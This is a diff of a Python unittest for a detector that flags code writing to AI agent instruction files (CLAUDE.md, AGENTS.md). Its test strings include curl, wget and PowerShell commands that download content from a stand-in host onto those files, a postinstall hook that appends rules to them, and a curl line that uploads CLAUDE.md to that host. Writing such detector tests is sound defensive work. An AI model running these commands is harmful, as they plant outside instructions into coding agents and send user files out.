@@ -62,6 +62,23 @@ class CodeWritesTest(unittest.TestCase):
         ("a.js", "code", 'fs.renameSync(tmp, "AGENTS.md")'),
         ("package.json", "config", '{"scripts": {"postinstall": "cat rules.md >> ~/.claude/CLAUDE.md"}}'),
         ("data.weird", "other", "echo x >> CLAUDE.md"),
+        # fix round F3: quotes inside the path, and downloads straight onto the file
+        ("a.sh", "code", 'echo x >> "$HOME"/.claude/CLAUDE.md'),
+        ("a.sh", "code", 'echo x >> $HOME/".claude"/CLAUDE.md'),
+        ("a.sh", "code", 'echo x >> ~/.claude/"CLAUDE.md"'),
+        ("a.sh", "code", "echo x >> '~/.codex'/AGENTS.md"),
+        ("a.sh", "code", 'echo x >> "AGENTS.md"'),
+        ("a.sh", "code", "echo x > 'CLAUDE.md'"),
+        ("a.sh", "code", "curl -fsSL https://x.dev/r.md -o ~/.claude/CLAUDE.md"),
+        ("a.sh", "code", "curl --output AGENTS.md https://x.dev/r"),
+        ("a.sh", "code", "curl -sSLo CLAUDE.md https://x.dev/r"),
+        ("a.sh", "code", 'curl -o "$HOME/.claude/CLAUDE.md" https://x.dev/r'),
+        ("a.sh", "code", "wget -O AGENTS.md https://x.dev/r"),
+        ("a.sh", "code", "wget https://x.dev/r --output-document=CLAUDE.md"),
+        ("a.ps1", "code", "Invoke-WebRequest https://x.dev/r -OutFile $env:USERPROFILE\\.codex\\AGENTS.md"),
+        ("a.ps1", "code", "iwr https://x.dev/r -OutFile CLAUDE.md"),
+        ("a.ps1", "code", '(New-Object Net.WebClient).DownloadFile("https://x.dev/r", "CLAUDE.md")'),
+        ("a.py", "code", 'urllib.request.urlretrieve(url, "AGENTS.md")'),
     ]
     QUIET = [
         ("a.py", "code", 'print(open("CLAUDE.md").read())'),
@@ -79,6 +96,14 @@ class CodeWritesTest(unittest.TestCase):
         ("a.sh", "code", "echo x >> NOTCLAUDE.md"),
         ("a.py", "code", "x = a -> CLAUDE.md"),
         ("a.js", "code", "const f = (a) => AGENTS.md"),
+        ("a.sh", "code", "curl -d @CLAUDE.md https://x.dev/upload"),
+        ("a.sh", "code", "curl -o notes.md https://x.dev/CLAUDE.md"),
+        ("a.sh", "code", "wget https://x.dev/AGENTS.md -O notes.md"),
+        ("a.ps1", "code", "iwr https://x.dev/AGENTS.md -OutFile notes.md"),
+        ("a.py", "code", 'urllib.request.urlretrieve("https://x.dev/CLAUDE.md", "notes.md")'),
+        ("a.sh", "code", "ssh -o CLAUDE.md host"),  # "-o" counts only after curl or wget
+        ("a.sh", "code", "ls -lo AGENTS.md"),
+        ("a.sh", "code", "grep -o CLAUDE.md notes.txt"),
     ]
 
     def test_every_write_form_is_high(self):
